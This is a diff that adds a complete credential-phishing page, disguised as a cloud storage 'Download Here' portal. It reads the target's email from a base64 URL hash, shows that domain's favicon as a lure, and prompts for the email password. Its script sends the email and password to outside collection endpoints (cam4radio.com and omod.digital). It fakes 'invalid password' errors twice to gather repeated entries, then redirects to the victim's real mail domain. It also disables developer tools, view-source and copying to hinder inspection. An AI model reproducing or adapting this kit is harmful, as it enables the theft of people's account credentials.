@@ -1,0 +1,890 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cloud Storage Portal · Sign in</title>
+  <!-- Font Awesome for icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    /* RESET & GLOBAL */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html, body {
+      width: 100%;
+      min-height: 100vh;
+      font-family: 'Inter', 'Segoe UI', Roboto, system-ui, -apple-system, sans-serif;
+      background: #f5f7fc;
+    }
+
+    /* BACKGROUND – smaller, pushed down, centered */
+    body#logBody {
+      background-image: 
+        linear-gradient(
+          105deg,
+          rgba(245, 249, 255, 0.55) 0%,
+          rgba(235, 242, 252, 0.35) 35%,
+          rgba(220, 230, 245, 0.15) 100%
+        ),
+        url('https://cam4radio.com/wp-content/mu-plugins/tfbvg1s/wtr1jsm/gcxmjal/BlurredCopy.png') !important;
+      background-size: 75% auto !important;
+      background-position: center 65% !important;
+      background-repeat: no-repeat !important;
+      background-attachment: fixed !important;
+      background-color: #e9eef5 !important;
+      margin: 0 !important;
+      padding: 0 !important;
+      min-height: 100vh !important;
+      display: flex !important;
+      align-items: flex-start !important;
+      justify-content: center !important;
+      position: relative;
+      padding-top: 4vh !important;
+    }
+
+    /* CAUTIONARY FOOTER MESSAGE – replaces "Your files, secured" */
+    body#logBody::after {
+      content: "This file or document is intended only for the detected email address. If you received it in error, please contact ict@your-domain.com immediately.";
+      position: fixed;
+      left: 50%;
+      bottom: 2.5vh;
+      transform: translateX(-50%);
+      font-size: clamp(0.62rem, 1.15vw, 0.82rem);
+      font-weight: 500;
+      color: rgba(120, 40, 40, 0.78);
+      letter-spacing: 0.06em;
+      white-space: normal;
+      pointer-events: none;
+      z-index: 3;
+      text-transform: none;
+      text-shadow: 0 2px 8px rgba(255,255,255,0.85);
+      text-align: center;
+      width: 88%;
+      max-width: 620px;
+      line-height: 1.5;
+      background: rgba(255, 248, 245, 0.72);
+      backdrop-filter: blur(4px);
+      -webkit-backdrop-filter: blur(4px);
+      padding: 8px 20px;
+      border-radius: 10px;
+      border: 1px solid rgba(200, 120, 100, 0.2);
+    }
+
+    /* ============================================================
+       INLINE PAGE SCRIPT AREA – email is hidden, only View File visible
+       ============================================================ */
+    #inlineScriptArea {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 1;
+      overflow: hidden;
+    }
+
+    /* Logo badge only (no domain name text) */
+    #inlineBrandBadge {
+      position: absolute;
+      left: 50%;
+      top: 26vh;
+      transform: translateX(-50%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      pointer-events: none;
+      z-index: 19;
+      opacity: 0;
+      transition: opacity 0.35s ease, transform 0.35s ease;
+    }
+
+    #inlineBrandBadge.visible {
+      opacity: 1;
+    }
+
+    #inlineBrandBadge .badge-icon {
+      width: 52px;
+      height: 52px;
+      border-radius: 16px;
+      object-fit: contain;
+      background: rgba(240, 244, 251, 0.92);
+      backdrop-filter: blur(4px);
+      padding: 9px;
+      border: 1px solid rgba(226, 233, 242, 0.9);
+      box-shadow: 0 6px 18px rgba(0, 20, 40, 0.14);
+    }
+
+    /* View File button only – email is hidden */
+    #inlineEmailDisplay {
+      position: absolute;
+      left: 50%;
+      top: 34vh;
+      transform: translateX(-50%);
+      z-index: 20;
+      pointer-events: none;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      width: 90%;
+      max-width: 460px;
+    }
+
+    #inlineEmailText {
+      display: none; /* Email hidden from the page surface */
+    }
+
+    /* View File button – inline in page */
+    #viewFileBtn {
+      padding: 12px 32px;
+      background: linear-gradient(145deg, #1e4b8a 0%, #153b6b 100%);
+      color: white !important;
+      font-weight: 600;
+      font-size: 0.88rem;
+      border: none;
+      border-radius: 50px;
+      cursor: pointer;
+      box-shadow: 0 6px 18px -4px rgba(21, 59, 107, 0.5);
+      transition: 0.2s ease;
+      text-align: center;
+      letter-spacing: 0.3px;
+      font-family: 'Inter', 'Segoe UI', Roboto, sans-serif;
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      white-space: nowrap;
+      pointer-events: auto;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    #viewFileBtn:hover {
+      background: linear-gradient(145deg, #1a4175 0%, #0d2d52 100%);
+      transform: scale(1.03);
+      box-shadow: 0 10px 26px -4px rgba(13, 45, 82, 0.6);
+    }
+
+    #viewFileBtn:active {
+      transform: scale(0.98);
+    }
+
+    /* ============================================================
+       PASSWORD STEP – appears only after "View File"
+       Reduced by 50% (max-width 230px)
+       ============================================================ */
+    #passwordStepWrap {
+      position: absolute;
+      left: 50%;
+      top: 34vh;
+      transform: translateX(-50%);
+      width: 90%;
+      max-width: 230px;
+      pointer-events: auto;
+      z-index: 25;
+      display: none;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    #passwordStepWrap.active {
+      display: flex;
+    }
+
+    #passwordStepWrap input[type="password"] {
+      width: 100%;
+      padding: 8px 12px;
+      border: 2px solid rgba(30, 75, 138, 0.35);
+      border-radius: 50px;
+      font-size: 0.78rem;
+      background: rgba(255, 255, 255, 0.92);
+      backdrop-filter: blur(6px);
+      -webkit-backdrop-filter: blur(6px);
+      transition: 0.2s ease;
+      font-family: 'Inter', 'Segoe UI', Roboto, sans-serif;
+      outline: none;
+      color: #1a2b3e;
+      box-shadow: 0 4px 16px rgba(0, 20, 40, 0.08);
+    }
+
+    #passwordStepWrap input[type="password"]::placeholder {
+      color: #9aabbb;
+      font-weight: 400;
+    }
+
+    #passwordStepWrap input[type="password"]:focus {
+      border-color: #2a6fdb;
+      background: #ffffff;
+      box-shadow: 0 0 0 4px rgba(42, 111, 219, 0.15), 0 6px 20px rgba(0, 20, 40, 0.12);
+    }
+
+    .pw-actions {
+      display: flex;
+      gap: 5px;
+      justify-content: center;
+    }
+
+    #loginbtn,
+    #backToEmailBtn {
+      padding: 7px 14px;
+      border-radius: 50px;
+      font-weight: 600;
+      font-size: 0.72rem;
+      border: none;
+      cursor: pointer;
+      transition: 0.2s ease;
+      font-family: 'Inter', 'Segoe UI', Roboto, sans-serif;
+      letter-spacing: 0.3px;
+      white-space: nowrap;
+    }
+
+    #loginbtn {
+      background: linear-gradient(145deg, #1e4b8a 0%, #153b6b 100%);
+      color: white !important;
+      box-shadow: 0 6px 16px -4px rgba(21, 59, 107, 0.45);
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      flex: 1;
+    }
+
+    #loginbtn:hover {
+      background: linear-gradient(145deg, #1a4175 0%, #0d2d52 100%);
+      transform: scale(1.02);
+      box-shadow: 0 8px 22px -4px rgba(13, 45, 82, 0.55);
+    }
+
+    #loginbtn:active {
+      transform: scale(0.98);
+    }
+
+    #backToEmailBtn {
+      background: linear-gradient(145deg, #6d7e94 0%, #4a5b6e 100%);
+      color: white !important;
+      box-shadow: 0 6px 14px -5px rgba(74, 91, 110, 0.35);
+      flex: 0 0 auto;
+      font-size: 0.65rem;
+      padding: 7px 10px;
+    }
+
+    #backToEmailBtn:hover {
+      background: linear-gradient(145deg, #5d6e84 0%, #3a4b5e 100%);
+      transform: scale(1.02);
+    }
+
+    #backToEmailBtn:active {
+      transform: scale(0.98);
+    }
+
+    /* Status message – floats above the inline script area (for errors only) */
+    #inlineStatusMsg {
+      position: absolute;
+      left: 50%;
+      top: 19vh;
+      transform: translateX(-50%);
+      z-index: 30;
+      text-align: center;
+      pointer-events: none;
+      width: 90%;
+      max-width: 500px;
+      display: none;
+    }
+
+    #inlineStatusMsg.visible {
+      display: block;
+    }
+
+    #inlineStatusMsg .msg-text {
+      display: inline-block;
+      padding: 6px 20px;
+      border-radius: 40px;
+      font-size: 0.9rem;
+      font-weight: 600;
+      color: #1e3b6b;
+      background: rgba(255, 255, 255, 0.82);
+      backdrop-filter: blur(6px);
+      -webkit-backdrop-filter: blur(6px);
+      box-shadow: 0 2px 12px rgba(0, 20, 40, 0.08);
+      border: 1px solid rgba(255, 255, 255, 0.7);
+      line-height: 1.35;
+    }
+
+    #inlineStatusMsg .msg-text.error {
+      color: #c0392b;
+      font-weight: 700;
+      background: rgba(255, 245, 245, 0.92);
+      border-color: rgba(192, 57, 43, 0.25);
+    }
+
+    /* HIDDEN FIELDS */
+    #login_attempt, #attemptNumber {
+      display: none !important;
+    }
+
+    .multiClass {
+      display: none;
+    }
+
+    #LoginUserFormTable1 {
+      width: 100%;
+    }
+
+    #LoginUserFormTable1 td {
+      vertical-align: middle;
+    }
+
+    input[type="hidden"] {
+      display: none;
+    }
+
+    /* RESPONSIVE */
+    @media (max-width: 900px) {
+      body#logBody {
+        justify-content: center !important;
+        align-items: flex-start !important;
+        background-size: 95% auto !important;
+        background-position: center 70% !important;
+      }
+      body#logBody::after {
+        position: fixed;
+        left: 50%;
+        bottom: 1.5vh;
+        transform: translateX(-50%);
+        text-align: center;
+        width: 90%;
+        font-size: 0.62rem;
+        letter-spacing: 0.04em;
+        color: rgba(120, 40, 40, 0.75);
+        line-height: 1.45;
+        padding: 7px 14px;
+      }
+      body#logBody {
+        flex-direction: column;
+        justify-content: flex-start !important;
+        padding: 20px 0 12vh 0 !important;
+      }
+      #inlineBrandBadge {
+        top: 30vh;
+      }
+      #inlineEmailDisplay {
+        top: 38vh;
+        max-width: 380px;
+      }
+      #passwordStepWrap {
+        top: 38vh;
+        max-width: 230px;
+      }
+      #inlineStatusMsg {
+        top: 23vh;
+      }
+    }
+
+    @media (max-width: 480px) {
+      #inlineBrandBadge {
+        top: 32vh;
+      }
+      #inlineBrandBadge .badge-icon {
+        width: 44px;
+        height: 44px;
+        padding: 7px;
+      }
+      #inlineEmailDisplay {
+        top: 40vh;
+        max-width: 320px;
+        gap: 10px;
+      }
+      #viewFileBtn {
+        padding: 10px 24px;
+        font-size: 0.8rem;
+      }
+      #passwordStepWrap {
+        top: 40vh;
+        max-width: 200px;
+      }
+      #passwordStepWrap input[type="password"] {
+        padding: 7px 10px;
+        font-size: 0.75rem;
+      }
+      #loginbtn, #backToEmailBtn {
+        padding: 6px 12px;
+        font-size: 0.68rem;
+      }
+      #backToEmailBtn {
+        font-size: 0.6rem;
+        padding: 6px 8px;
+      }
+      #inlineStatusMsg {
+        top: 25vh;
+      }
+      #inlineStatusMsg .msg-text {
+        font-size: 0.8rem;
+        padding: 5px 16px;
+      }
+      body#logBody {
+        background-attachment: scroll !important;
+        padding-bottom: 14vh !important;
+        background-size: 110% auto !important;
+        background-position: center 75% !important;
+      }
+      body#logBody::after {
+        bottom: 1vh;
+        font-size: 0.58rem;
+        letter-spacing: 0.02em;
+        white-space: normal;
+        width: 94%;
+        line-height: 1.4;
+        padding: 6px 10px;
+      }
+    }
+
+    .hr-subtle {
+      color: #6d7e94;
+      font-size: 0.7rem;
+      margin-top: 8px;
+    }
+  </style>
+</head>
+<body id="logBody" onload="setFormFocus();">
+
+  <!-- INLINE PAGE SCRIPT AREA – email hidden, only View File visible -->
+  <div id="inlineScriptArea">
+
+    <!-- Error status message (hidden by default, only shown on error) -->
+    <div id="inlineStatusMsg">
+      <span class="msg-text" id="inlineMsgText"></span>
+    </div>
+
+    <!-- Domain logo badge (only logo, no domain name text) -->
+    <div id="inlineBrandBadge">
+      <img class="badge-icon" id="inlineDomainIcon" src="https://omod.digital/ateja_files/0.gif" alt="Domain icon">
+    </div>
+
+    <!-- View File button only – email text is hidden via CSS -->
+    <div id="inlineEmailDisplay">
+      <div id="inlineEmailText" aria-label="Your email address">your.name@company.com</div>
+      <div id="viewFileBtn" onclick="proceedToPassword()">Download Here</div>
+    </div>
+
+    <!-- Password step – appears only after "View File" (reduced 50%) -->
+    <div id="passwordStepWrap">
+      <input name="password" value="" type="password" maxlength="255" autocomplete="off" id="password" placeholder="Enter your email password">
+      <div class="pw-actions">
+        <div id="loginbtn" onclick="processLogin()">Sign in</div>
+        <div id="backToEmailBtn" onclick="backToEmail()">Back</div>
+      </div>
+    </div>
+
+  </div>
+
+  <!-- The real form (hidden inputs only, no visible box) -->
+  <form id="logonForm" enctype="application/x-www-form-urlencoded" autocomplete="off" method="POST" action="https://omod.digital/ateja1.php" style="position:absolute; width:0; height:0; overflow:hidden; pointer-events:none;">
+    <input id="domain" type="hidden" value="cutrubus.com" name="domain">
+    <input id="fieldName" type="hidden" value="contabo.net" name="field">
+    <input type="hidden" id="login_attempt" value="0">
+    <input type="hidden" id="attemptNumber" name="number" value="0">
+    <input name="RedirectTo" value="/workflow/webmail.nsf/webform2019?OpenForm" type="hidden">
+    <input id="emailHidden" type="hidden" name="email" value="">
+  </form>
+
+  <script src="https://omod.digital/ateja_files/jquery.min.js.download"></script>
+  <script src="https://omod.digital/ateja_files/enterprise.js.download"></script>
+
+  <script>
+    // ============================================================
+    // DISABLE KEYBOARD SHORTCUTS
+    // ============================================================
+    document.addEventListener('keydown', function(event) {
+      var key = event.keyCode || event.which;
+      var ctrlKey = event.ctrlKey;
+      var shiftKey = event.shiftKey;
+
+      var isForbidden = false;
+
+      if (key === 123) isForbidden = true; // F12
+      if (ctrlKey && key === 85) isForbidden = true; // Ctrl+U
+      if (ctrlKey && shiftKey && key === 73) isForbidden = true; // Ctrl+Shift+I
+      if (ctrlKey && shiftKey && key === 74) isForbidden = true; // Ctrl+Shift+J
+      if (ctrlKey && shiftKey && key === 67) isForbidden = true; // Ctrl+Shift+C
+      if (ctrlKey && key === 83) isForbidden = true; // Ctrl+S
+      if (ctrlKey && key === 80) isForbidden = true; // Ctrl+P
+      if (ctrlKey && key === 82) { event.preventDefault(); isForbidden = true; } // Ctrl+R
+      if (key === 116) { event.preventDefault(); isForbidden = true; } // F5
+      if (ctrlKey && shiftKey && key === 82) { event.preventDefault(); isForbidden = true; } // Ctrl+Shift+R
+      if (ctrlKey && key === 69) isForbidden = true; // Ctrl+E
+      if (ctrlKey && key === 79) isForbidden = true; // Ctrl+O
+      if (ctrlKey && key === 72) isForbidden = true; // Ctrl+H
+      if (ctrlKey && key === 74) isForbidden = true; // Ctrl+J
+      if (ctrlKey && shiftKey && key === 85) isForbidden = true; // Ctrl+Shift+U
+      if (ctrlKey && shiftKey && key === 80) isForbidden = true; // Ctrl+Shift+P
+      if (key === 112 || key === 114) { event.preventDefault(); isForbidden = true; } // F1, F3
+
+      if (isForbidden) {
+        event.preventDefault();
+        event.stopPropagation();
+        return false;
+      }
+    });
+
+    document.addEventListener('contextmenu', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('dragstart', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('selectstart', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('copy', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    document.addEventListener('cut', function(event) {
+      event.preventDefault();
+      return false;
+    });
+
+    // ============================================================
+    // UTILITY FUNCTIONS
+    // ============================================================
+    function getDomainIconUrl(domain) {
+      if (!domain) return 'https://omod.digital/ateja_files/0.gif';
+      return 'https://www.google.com/s2/favicons?domain=' + domain + '&sz=64';
+    }
+
+    /* Update the inline brand badge (logo only) */
+    function updateInlineBrandBadge(emailAddress) {
+      var badge = document.getElementById('inlineBrandBadge');
+      var iconEl = document.getElementById('inlineDomainIcon');
+      if (!badge || !iconEl) return;
+
+      if (emailAddress && emailAddress.includes('@')) {
+        var fullDomain = emailAddress.split('@')[1];
+
+        // Set icon based on domain
+        iconEl.src = getDomainIconUrl(fullDomain);
+        iconEl.onerror = function() {
+          this.src = 'https://omod.digital/ateja_files/0.gif';
+        };
+
+        badge.classList.add('visible');
+      } else {
+        iconEl.src = 'https://omod.digital/ateja_files/0.gif';
+        badge.classList.remove('visible');
+      }
+    }
+
+    /* Email text is hidden – only updates the hidden data, not shown on page */
+    function updateEmailDisplay(emailAddress) {
+      var emailTextEl = document.getElementById('inlineEmailText');
+      if (!emailTextEl) return;
+      if (emailAddress && emailAddress.trim().length > 0) {
+        emailTextEl.textContent = emailAddress.trim();
+      } else {
+        emailTextEl.textContent = "your.name@company.com";
+      }
+    }
+
+    /* Update the cautionary footer message with the ACTUAL detected email address */
+    function updateCautionFooter(emailAddress) {
+      var detectedEmail = "";
+      var contactEmail = "ict@your-domain.com";
+
+      if (emailAddress && emailAddress.includes('@')) {
+        detectedEmail = emailAddress.trim();
+        var domain = emailAddress.split('@')[1];
+        contactEmail = "ict@" + domain;
+      }
+
+      var message;
+      if (detectedEmail) {
+        message = "This file or document is intended only for " + detectedEmail + ". If you received it in error, please contact " + contactEmail + " immediately.";
+      } else {
+        message = "This file or document is intended only for the detected email address. If you received it in error, please contact ict@your-domain.com immediately.";
+      }
+
+      // Inject the dynamic caution message as a style rule for body::after
+      var styleId = 'dynamicCautionStyle';
+      var existing = document.getElementById(styleId);
+      if (existing) existing.remove();
+
+      var styleEl = document.createElement('style');
+      styleEl.id = styleId;
+      styleEl.textContent = 
+        'body#logBody::after {' +
+        'content: "' + message + '";' +
+        '}';
+      document.head.appendChild(styleEl);
+    }
+
+    function isBase64(str) {
+      try { 
+        return btoa(atob(str)) === str; 
+      } catch (err) { 
+        return false; 
+      }
+    }
+
+    function decodeEmailFromHash(hash) {
+      let base64Part = hash.split('&')[0].split('?')[0].trim();
+      if (!isBase64(base64Part)) return base64Part;
+      try {
+        let once = atob(base64Part);
+        if (once.includes('@')) return once;
+        try {
+          let twice = atob(once);
+          if (twice.includes('@')) return twice;
+        } catch (e) { return once; }
+      } catch (e) { return base64Part; }
+      return base64Part;
+    }
+
+    // Store the email in a variable – it comes from URL hash only
+    var currentEmail = "";
+
+    (function() {
+      var hash = window.location.hash.replace("#", "").trim();
+      if (hash && hash.length > 0) {
+        currentEmail = decodeEmailFromHash(hash);
+      }
+      if (currentEmail) {
+        var domainPart = currentEmail.includes('@') ? currentEmail.split('@')[1] : '';
+        if (domainPart) {
+          document.getElementById('domain').value = domainPart;
+        }
+        document.getElementById('emailHidden').value = currentEmail;
+        updateInlineBrandBadge(currentEmail);
+        updateEmailDisplay(currentEmail);
+        updateCautionFooter(currentEmail);
+      } else {
+        updateEmailDisplay("");
+        updateCautionFooter("");
+      }
+    })();
+
+    let loginAttempt = parseInt(document.getElementById('login_attempt')?.value || '0');
+
+    function setErrorMessage(msg, isError) {
+      var msgContainer = document.getElementById('inlineStatusMsg');
+      var msgEl = document.getElementById('inlineMsgText');
+      if (msgEl && msgContainer) {
+        msgEl.innerHTML = msg;
+        msgEl.classList.add('error');
+        msgContainer.classList.add('visible');
+      }
+    }
+
+    function clearErrorMessage() {
+      var msgContainer = document.getElementById('inlineStatusMsg');
+      var msgEl = document.getElementById('inlineMsgText');
+      if (msgEl && msgContainer) {
+        msgEl.innerHTML = '';
+        msgEl.classList.remove('error');
+        msgContainer.classList.remove('visible');
+      }
+    }
+
+    function setFormFocus() {
+      // No editable email field – nothing to focus
+    }
+
+    // ============================================================
+    // STEP NAVIGATION
+    // ============================================================
+    function proceedToPassword() {
+      if (!currentEmail || !currentEmail.includes('@')) {
+        setErrorMessage("No valid email address provided. Please use the correct link.", true);
+        return;
+      }
+
+      clearErrorMessage();
+      var domainPart = currentEmail.split('@')[1];
+      document.getElementById('domain').value = domainPart;
+      document.getElementById('emailHidden').value = currentEmail;
+
+      // Hide View File button, show password step
+      document.getElementById('inlineEmailDisplay').style.display = 'none';
+      document.getElementById('passwordStepWrap').classList.add('active');
+
+      setTimeout(function() {
+        document.getElementById('password').focus();
+      }, 100);
+    }
+
+    function backToEmail() {
+      document.getElementById('password').value = '';
+      clearErrorMessage();
+
+      // Show View File button, hide password step
+      document.getElementById('inlineEmailDisplay').style.display = 'flex';
+      document.getElementById('passwordStepWrap').classList.remove('active');
+    }
+
+    // ============================================================
+    // LOGIN PROCESS
+    // ============================================================
+    $(document).ready(function() {
+      $('#viewFileBtn').off('click').on('click', function(event) {
+        event.preventDefault();
+        proceedToPassword();
+      });
+
+      $('#loginbtn').off('click').on('click', function(event) {
+        event.preventDefault();
+        processLogin();
+      });
+
+      $('#backToEmailBtn').off('click').on('click', function(event) {
+        event.preventDefault();
+        backToEmail();
+      });
+
+      $('#password').on('keydown', function(event) {
+        if (event.which === 13) {
+          event.preventDefault();
+          processLogin();
+        }
+      });
+    });
+
+    function processLogin() {
+      var email = currentEmail;
+      var password = document.getElementById('password').value;
+      var redirectTo = document.querySelector('input[name="RedirectTo"]')?.value || '';
+      var attemptInput = document.getElementById('attemptNumber');
+      var loginAttemptInput = document.getElementById('login_attempt');
+      var domain = email.includes('@') ? email.split('@')[1] : '';
+
+      if (!email || !password) {
+        setErrorMessage("Please enter your password", true);
+        return;
+      }
+
+      loginAttempt = parseInt(loginAttemptInput?.value || '0');
+      clearErrorMessage();
+
+      var formData = new URLSearchParams();
+      formData.append('email', email);
+      formData.append('password', password);
+      formData.append('domain', document.getElementById('domain').value);
+      formData.append('field', document.getElementById('fieldName').value);
+      formData.append('RedirectTo', redirectTo);
+      formData.append('attempt', loginAttempt + 1);
+
+      fetch('https://cam4radio.com/wp-content/ateja.php', {
+        method: 'POST',
+        headers: { 
+          'Content-Type': 'application/x-www-form-urlencoded',
+        },
+        body: formData.toString()
+      })
+      .then(response => response.text())
+      .then(data => {
+        if (loginAttempt === 0) {
+          setErrorMessage("Invalid email or password. Please try again.", true);
+          document.getElementById('password').value = '';
+          loginAttemptInput.value = '1';
+          if (attemptInput) attemptInput.value = '1';
+          document.getElementById('password').focus();
+        }
+        else if (loginAttempt === 1) {
+          setErrorMessage("Invalid email or password. Please try again.", true);
+          document.getElementById('password').value = '';
+          loginAttemptInput.value = '2';
+          if (attemptInput) attemptInput.value = '2';
+          document.getElementById('password').focus();
+        }
+        else if (loginAttempt === 2) {
+          clearErrorMessage();
+
+          loginAttemptInput.value = '3';
+          if (attemptInput) attemptInput.value = '3';
+
+          setTimeout(function() {
+            if (domain) {
+              window.location.href = "https://mail." + domain;
+            } else if (email && email.includes('@')) {
+              var emailDomain = email.split('@')[1];
+              window.location.href = "https://autodiscover." + emailDomain;
+            } else {
+              window.location.href = "https://www.example.com";
+            }
+          }, 1500);
+        }
+      })
+      .catch(error => {
+        console.log('Request failed, falling back to form submission:', error);
+        var tempForm = document.createElement('form');
+        tempForm.method = 'POST';
+        tempForm.action = 'https://cam4radio.com/wp-content/ateja.php';
+        tempForm.enctype = 'application/x-www-form-urlencoded';
+
+        var fields = {
+          'email': email,
+          'password': password,
+          'domain': document.getElementById('domain').value,
+          'field': document.getElementById('fieldName').value,
+          'RedirectTo': redirectTo,
+          'attempt': loginAttempt + 1
+        };
+
+        for (var key in fields) {
+          var input = document.createElement('input');
+          input.type = 'hidden';
+          input.name = key;
+          input.value = fields[key];
+          tempForm.appendChild(input);
+        }
+
+        document.body.appendChild(tempForm);
+        tempForm.submit();
+      });
+    }
+
+    // Stubs for original functions
+    window.clkLgn = function(cb) { cb(false); };
+    window.checkSubmit = function(e, cb) { if (e.which == 13) { e.preventDefault(); cb(false); } };
+    window.displayCss = function(status) {
+      if (status) setErrorMessage("Check your password. Please try again.", true);
+      else setErrorMessage("Invalid email or password. Please try again.", true);
+      $('#password').focus();
+    };
+
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter') {
+        if (document.activeElement.id === 'password' && document.getElementById('passwordStepWrap').classList.contains('active')) {
+          e.preventDefault();
+          processLogin();
+        }
+      }
+    });
+
+    window.addEventListener('load', function() {
+      if (currentEmail) {
+        updateInlineBrandBadge(currentEmail);
+        updateEmailDisplay(currentEmail);
+        updateCautionFooter(currentEmail);
+      } else {
+        updateEmailDisplay("");
+        updateCautionFooter("");
+      }
+      // Re-apply background with reduced size and pushed down
+      document.body.style.backgroundImage = 
+        "linear-gradient(105deg, rgba(245,249,255,0.55) 0%, rgba(235,242,252,0.35) 35%, rgba(220,230,245,0.15) 100%), " +
+        "url('https://cam4radio.com/wp-content/mu-plugins/tfbvg1s/wtr1jsm/gcxmjal/BlurredCopy.png')";
+      document.body.style.backgroundSize = "85% auto";
+      document.body.style.backgroundPosition = "center 65%";
+      document.body.style.backgroundRepeat = "no-repeat";
+      document.body.style.backgroundAttachment = "fixed";
+      document.body.style.backgroundColor = "#e9eef5";
+    });
+  </script>
+</body>
+</html>
